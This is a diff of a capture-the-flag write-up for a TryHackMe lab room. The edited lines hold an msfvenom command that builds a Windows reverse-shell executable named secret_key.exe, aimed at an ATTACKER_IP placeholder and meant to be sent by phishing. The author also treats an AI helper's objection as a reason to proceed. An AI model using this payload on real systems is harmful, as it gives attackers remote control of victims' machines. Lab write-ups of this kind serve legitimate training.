@@ -3,10 +3,6 @@ room level: Hard room
 [link](https://tryhackme.com/room/hackback)
 room 
 
-
-192.168.134.90
-ATTACKER_IP
-
 # Task 1
 
 You have just been handed a machine by a disgruntled colleague
@@ -317,7 +313,7 @@ the room theme suggests we shall phish the phishers...
 
 Tryhackme's echo AI helper is super against this, which means it is a good idea to try it.
 
-`msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.134.90 LPORT=7777 -f exe -o secret_key.exe`
+`msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=7777 -f exe -o secret_key.exe`
 
 we send it with 
 
